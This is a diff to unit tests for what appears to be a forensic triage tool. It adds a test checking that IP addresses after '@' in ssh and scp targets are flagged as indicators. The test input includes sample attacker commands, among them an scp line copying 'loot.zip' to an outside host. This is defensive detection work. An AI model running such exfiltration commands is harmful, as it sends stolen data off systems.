@@ -23,6 +23,17 @@ def timeline_times(record) -> list[tuple[str, str]]:
     return [(event["timestamp"], event["timestamp_kind"]) for event in iter_artifact_detail_events(record.artifact_type, record.details)]
 
 
+def evidence_indicators(text: str) -> tuple[set[tuple[str, str]], dict[str, int]]:
+    """Indicators and rejected-token counts of one evidence text field."""
+    from rapidtriage.core.indicators import build_indicator_summary
+
+    with tempfile.TemporaryDirectory() as tmp:
+        path = Path(tmp) / "messages.json"
+        path.write_text(json.dumps({"artifacts": [{"details": {"message": text}}]}), encoding="utf-8")
+        result = build_indicator_summary({"outputs": {"artifacts_messages": str(path)}})
+    return {(item["type"], item["value"]) for item in result["indicators"]}, result["summary"]["rejected_token_counts"]
+
+
 class Volatility2Ipv6EndpointTests(unittest.TestCase):
     """HM-01: Volatility 2 writes IPv6 endpoints as "addr:port" without brackets."""
 
@@ -138,6 +149,15 @@ class UnreadableMemoryDumpTests(unittest.TestCase):
         self.assertIn("memory-dump-read-error", details["risk_flags"])
         self.assertTrue(details["scan_truncated"])
         self.assertFalse(details["triage_recommendation"].startswith("No high-value"))
+
+
+class AddressAfterAtSignTests(unittest.TestCase):
+    """HM-05: a public address after "@" (ssh/scp target, credentials in a URL) is an indicator."""
+
+    def test_ssh_and_scp_targets_are_ip_indicators(self) -> None:
+        found, _rejected = evidence_indicators("ssh root@45.33.32.156\nscp loot.zip admin@93.184.216.34:/tmp/\nnpm i left-pad@1.2.3.4")
+        ips = {value for kind, value in found if kind == "ip"}
+        self.assertEqual(ips, {"45.33.32.156", "93.184.216.34"})
 
 
 if __name__ == "__main__":
